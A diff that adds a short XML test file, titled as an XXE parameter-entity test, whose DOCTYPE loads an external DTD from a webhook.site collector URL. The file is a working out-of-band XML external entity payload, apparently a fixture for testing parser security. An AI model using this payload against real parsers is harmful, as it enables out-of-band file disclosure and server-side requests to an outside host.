@@ -1,0 +1,8 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE foo [
+  <!ENTITY % remote SYSTEM "https://da8bb7f3-d4ea-4dfd-8597-c0af2bbfde47.webhook.site/xxe-dtd">
+  %remote;
+]>
+<root>
+  <title>XXE Parameter Entity Test</title>
+</root>
